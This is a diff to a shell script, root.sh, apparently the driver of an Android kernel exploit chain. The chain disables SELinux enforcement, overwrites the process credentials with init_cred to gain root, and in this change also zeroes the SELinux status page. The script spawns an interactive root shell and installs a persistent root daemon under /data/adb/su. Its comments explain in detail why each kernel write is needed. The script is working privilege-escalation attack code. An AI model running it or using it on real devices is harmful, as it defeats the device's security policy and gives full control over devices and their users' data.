@@ -6,6 +6,7 @@
 #   2. --stack-probe    selinux_state <- a value with enforcing=0 but
 #                       initialized!=0, i.e. a 64K-aligned image offset
 #   3. --root-write     task->cred <- init_cred
+#   4. --status-page    status_page->enforcing <- 0
 #
 # Step 2 is not optional. Without it the cred write still lands uid 0, but the
 # process sits in the kernel domain and is denied capability{setuid,setgid} and
@@ -15,6 +16,14 @@
 # security_secid_to_secctx returns -EINVAL for every binder transaction that
 # crosses a domain: system_server dies ~10 min later and the panel goes black.
 # See the "Side effect" section of ../README_S3290.md.
+#
+# Step 4 is not optional either.  libselinux answers selinux_status_getenforce()
+# from the page that /sys/fs/selinux/status mmaps, and the only writer of that
+# page is sel_write_enforce(), which never runs while state->enforcing is
+# already 0.  Without step 4 /sys/fs/selinux/enforce reads 0 while every process
+# on the fast path still believes the kernel is enforcing.  It has to run as
+# root: the perf breakpoints it uses sit in kernel space, and
+# kernel/events/hw_breakpoint.c refuses those without CAP_SYS_ADMIN.
 #
 # Usage, on the device:
 #   ./root.sh                 # id
@@ -58,8 +67,21 @@ if [ "$(cat /sys/fs/selinux/enforce 2>/dev/null)" != "0" ]; then
   exit 1
 fi
 
+# Step 4, as root: zero the SELinux status page so the libselinux fast path
+# agrees with /sys/fs/selinux/enforce.  Non-fatal: root still works without it,
+# the fast path just keeps reporting 1.  Prefer the daemon (no second chain);
+# fall back to another --root-write when it is not up yet.
+zero_status_page() {
+  if [ -x "$DIR/su" ] && "$DIR/su" -c true >/dev/null 2>&1; then
+    "$DIR/su" -c "'$G' --status-page" 2>/dev/null | grep -q "agree: permissive"
+  else
+    "$G" --root-write "'$G' --status-page" 2>/dev/null | grep -q "agree: permissive"
+  fi
+}
+
 if [ "${1:-}" = "-i" ]; then
-  exec env KASLR_SLIDE=$S "$G" --root-write "exec /system/bin/sh -i"
+  exec env KASLR_SLIDE=$S "$G" --root-write \
+    "'$G' --status-page >/dev/null 2>&1; exec /system/bin/sh -i"
 fi
 
 # Bring the root daemon up (idempotent: a second bind fails quietly), so that
@@ -75,6 +97,7 @@ if [ "${1:-}" = "-d" ]; then
   KASLR_SLIDE=$S "$G" --root-write "mkdir -p /data/adb/su; $DAEMON true" >/dev/null 2>&1
   sleep 1
   pidof sud >/dev/null 2>&1 && echo "root daemon running" || echo "root daemon failed to start"
+  zero_status_page || echo "root.sh: warning: status page not zeroed" >&2
   exit 0
 fi
 
@@ -83,3 +106,5 @@ KASLR_SLIDE=$S "$G" --root-write "mkdir -p /data/adb/su; $DAEMON ( ${1:-id} ) > 
 sleep 1
 cat "$OUT" 2>/dev/null
 rm -f "$OUT"
+
+zero_status_page || echo "root.sh: warning: status page not zeroed" >&2
